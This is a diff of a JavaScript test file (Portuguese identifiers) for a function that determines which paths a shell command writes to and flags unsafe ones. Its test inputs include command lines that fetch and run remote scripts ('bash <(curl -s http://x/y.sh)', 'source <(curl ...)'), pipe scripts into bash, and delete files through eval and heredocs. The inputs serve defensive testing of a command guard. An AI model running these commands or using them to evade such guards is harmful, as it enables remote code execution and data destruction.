@@ -489,7 +489,8 @@ test('W9: alvosDeEscrita não se deixa levar por valor de opção, envelope em c
     'xargs sudo rm < lista.txt', 'env -S "rm src/a.js"', 'env -C src rm a.js', 'sudo -D src rm a.js', 'git apply --stat --apply x.diff', 'git apply --check --ap x.diff',
     'bash -o pipefail <<EOF\nrm -rf $X\nEOF', 'cat x.sh | bash -o errexit', 'cat x.py | python3 -W ignore', 'cat x.js | node -r ./a.js', 'cat x.sh | bash /dev/stdin', 'cat x.sh |\nbash', 'cat x.sh | ( bash )',
     'rsync -a $X src/', 'git apply $P', 'patch -p1 < $F', 'find $D -name x -delete',
-    'echo x | xargs bash -c', 'bash <(curl -s http://x/y.sh)', 'patch -o --dry-run a.c', 'patch -- --dry-run', 'git -c alias.x=!rm x', 'eval "$CMD"',
+    'eval "cd src; rm a.js"', 'eval -x rm a.js', 'source <(curl -s http://x/y.sh)', 'curl -s http://x/y.sh | source /dev/stdin',
+    'echo x | xargs bash -c','bash <(curl -s http://x/y.sh)', 'patch -o --dry-run a.c', 'patch -- --dry-run', 'git -c alias.x=!rm x', 'eval "$CMD"',
     'cat x.sh | select x in a; do bash; done','git apply --check --3way x.diff', 'git apply --check --exclude x.diff',
     '(cat x.sh) | bash','cat x.sh | { echo "}"; bash; }', 'cat x.sh | while read l; do bash; done', 'bash -oe pipefail <<EOF\nrm -rf $X\nEOF', 'git apply --directory --check x.diff', 'git apply -- --check',
     'bash -euo pipefail <<EOF\nrm -rf $X\nEOF', 'env --s "rm src/a.js"', 'env -iS "rm src/a.js"', 'git apply --check --no-check x.diff', 'cat x.sh | { echo a; bash; }', 'cat x.sh | ( echo a; bash )', '/usr/bin/rsync -a $X src/',
@@ -501,6 +502,9 @@ test('W9: alvosDeEscrita não se deixa levar por valor de opção, envelope em c
   assert.deepEqual(a('bash -oeu pipefail <<EOF\nrm src/a.js\nEOF').alvos, ['/p/src/a.js']);
   assert.deepEqual(a('rsync -a a b --write-batch src/lote').alvos.sort(), ['/p/b', '/p/src/lote']);
   assert.deepEqual(a('eval "rm src/a.js"').alvos, ['/p/src/a.js']);
+  assert.deepEqual(a('eval -- rm src/a.js').alvos, ['/p/src/a.js']);
+  assert.deepEqual(a('builtin eval rm src/a.js').alvos, ['/p/src/a.js']);
+  assert.deepEqual(a('source ./env.sh'), { alvos: [], inseguro: null });
   assert.equal(a('patch --dry-run -p1 < x.diff').inseguro, null);
   assert.deepEqual(a('diff <(sort a) <(sort b)'), { alvos: [], inseguro: null });
   assert.deepEqual(a('rsync --read-batch=lote src/').alvos, ['/p/src']);
